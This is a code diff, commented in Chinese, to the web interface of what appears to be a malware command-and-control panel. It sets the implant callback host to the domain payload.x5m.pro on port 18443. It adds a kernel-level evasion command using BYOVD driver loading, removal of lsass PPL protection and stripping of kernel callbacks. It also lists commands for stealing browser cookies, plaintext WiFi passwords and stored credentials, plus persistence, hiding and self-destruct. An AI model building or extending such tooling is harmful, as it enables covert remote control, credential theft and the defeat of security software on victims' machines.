@@ -1354,8 +1354,10 @@ details.adv:not([open]) .advbody{display:none}
 
           <div class="pf">
             <label>回连地址</label>
-            <select id="b-host"><option value="127.0.0.1">127.0.0.1（本机测试）</option></select>
-            <div class="hint" id="host-hint">目标机在别的机器上时，要选局域网 IP，否则连不回来。</div>
+            <input id="b-host" list="host-list" value="payload.x5m.pro"
+                   placeholder="域名或 IP，例如 payload.x5m.pro">
+            <datalist id="host-list"></datalist>
+            <div class="hint" id="host-hint">填域名或 IP 都行。域名要能解析到服务端，走 CDN/反代时用域名比用 IP 稳。</div>
           </div>
 
           <div class="pf">
@@ -1503,7 +1505,9 @@ details.adv:not([open]) .advbody{display:none}
           </div>
           <div id="dv-g-build" class="pf">
             <div class="frow">
-              <div><label>回连地址</label><select id="dv-host"></select></div>
+              <div><label>回连地址</label>
+                <input id="dv-host" list="host-list" value="payload.x5m.pro"
+                       placeholder="域名或 IP"></div>
               <div style="max-width:78px"><label>端口</label><input id="dv-port" value="18443"></div>
             </div>
             <div class="frow">
@@ -2385,6 +2389,10 @@ const CMD_SPEC = [
   {n:"syscall", g:"evasion", u:"syscall [action=status|ssn|selftest|spoof] [name=]",
    d:"直接系统调用 + 调用栈伪造：看 ntdll hook、解 SSN、装配 syscall 桩",
    ex:"syscall action=status", p:["action","name"]},
+  {n:"kernel", g:"evasion",
+   u:"kernel action=status|host|load|unload|dev|ppl|cb|mods [svc=] [sys=] [path=] [ioctl=] [proc=] [wipe=0|1]",
+   d:"内核层：注册成服务宿主、NtLoadDriver 装驱动、借 BYOVD 拿内核读写、查卸 lsass 的 PPL、看/摘内核回调。只有 C# 载荷有这层",
+   ex:"kernel action=status", p:["action","svc","sys","path","ioctl","in","outlen","proc","wipe"]},
   {n:"browser", g:"cred", u:"browser", d:"浏览器历史/书签/Cookie 概况", ex:"browser"},
   {n:"wifi", g:"cred", u:"wifi", d:"本机保存的全部 WiFi 密码（明文）", ex:"wifi"},
   {n:"cmdkey", g:"cred", u:"cmdkey", d:"凭据管理器里的条目", ex:"cmdkey"},
@@ -2923,6 +2931,7 @@ const QUICK = [
   ["事件驻留", "evtpersist add trigger=process"], ["隐藏", "hide"],
   ["内存隐藏", "memhide"], ["后渗透", "loot"],
   ["系统调用", "syscall"],
+  ["内核层", "kernel action=status"],
   ["对抗", "evasion"], ["清痕自毁", "selfdestruct"],
 ];
 function renderChips() {
@@ -3638,24 +3647,35 @@ function renderSummary() {
   ).join("");
 }
 
-/* 回连地址下拉：从 /api/env 拉本机所有 IPv4，并同步服务端真实端口 */
+/* 回连地址候选：从 /api/env 拉本机所有 IPv4 填进 datalist，并同步服务端真实端口。
+ *
+ * 这里只填「候选」，绝不覆盖输入框里的值。上一版是无条件
+ * sel.value = lan，把默认域名和操作员手填的内容全冲掉了——
+ * 而且它是个 <select>，物理上就填不进域名。
+ */
 async function loadHosts() {
-  const sel = $("b-host");
-  const sel2 = $("dv-host");
+  const inp = $("b-host");
+  const inp2 = $("dv-host");
+  const dl = $("host-list");
   try {
     const j = await api("/api/env");
     const ips = j.ips || [];
-    const html = ips.map((ip, i) => {
-      const label = ip.startsWith("127.") ? ip + "（本机测试）"
-                  : (ip + "（局域网/公网）");
-      return '<option value="' + esc(ip) + '"' + (i === 0 ? " selected" : "") +
-             ">" + esc(label) + "</option>";
-    }).join("") || '<option value="127.0.0.1">127.0.0.1</option>';
-    sel.innerHTML = html;
-    if (sel2) sel2.innerHTML = html;
-    // 默认选中第一个非 127 地址
-    const lan = ips.find(ip => !ip.startsWith("127."));
-    if (lan) { sel.value = lan; if (sel2) sel2.value = lan; }
+
+    // 候选列表：本机所有 IPv4 + 服务端给的默认域名
+    const opts = [];
+    const seen = {};
+    const push = (v, label) => {
+      if (!v || seen[v]) return;
+      seen[v] = 1;
+      opts.push('<option value="' + esc(v) + '">' + esc(label || v) + "</option>");
+    };
+    if (j.default_host) push(j.default_host, j.default_host + "（默认）");
+    ips.forEach(ip => push(ip, ip.startsWith("127.") ? ip + "（本机测试）" : ip + "（本机网卡）"));
+    if (dl) dl.innerHTML = opts.join("");
+
+    // 只在输入框为空时补默认值，已经有内容就不动
+    if (inp && !inp.value.trim() && j.default_host) inp.value = j.default_host;
+    if (inp2 && !inp2.value.trim() && j.default_host) inp2.value = j.default_host;
 
     // 端口必须与服务端实际监听一致。硬编码 8443 而服务器在 18443 时，
     // 载荷连的是空端口，握手被拒，服务端不会有任何连接日志。
@@ -3667,15 +3687,17 @@ async function loadHosts() {
     // 三个传输各自的实际监听端口，供 doBuild() 做错配拦截
     S.envPorts = j.ports || null;
 
-    $("host-hint").textContent = lan
-      ? "已自动选中最可能的地址 " + lan + "，端口 " + (j.default_port || "") +
-        " 取自服务端实际监听值。载荷在本机跑就选 127.0.0.1。"
-      : "只找到回环地址，目标机在别的机器上时需要手动填可达 IP。";
+    const cur = (inp && inp.value.trim()) || "";
+    $("host-hint").textContent = cur
+      ? "当前回连 " + cur + "，端口 " + (j.default_port || "") +
+        " 取自服务端实际监听值。载荷在本机跑就填 127.0.0.1。"
+      : "只找到回环地址，目标机在别的机器上时需要手动填可达 IP 或域名。";
     // 回连地址与端口在这里才填进控件，摘要必须之后重算
     renderSummary();
   } catch (e) {
-    sel.innerHTML = '<option value="127.0.0.1">127.0.0.1</option>';
-    if (sel2) sel2.innerHTML = '<option value="127.0.0.1">127.0.0.1</option>';
+    if (dl && !dl.innerHTML) {
+      dl.innerHTML = '<option value="127.0.0.1">127.0.0.1（本机测试）</option>';
+    }
   }
 }
 
